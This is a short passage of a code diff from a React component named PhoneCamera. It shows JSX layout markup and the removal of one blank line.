                                 <div style={{ display: 'flex', gap: '10px', marginBottom: '10px' }}>
                                     <button
@@ -515,7 +474,6 @@ export default function PhoneCamera() {
                                     ))}
                                 </div>
                             </div>
-
                         </div>
                     </div>
                 </div>
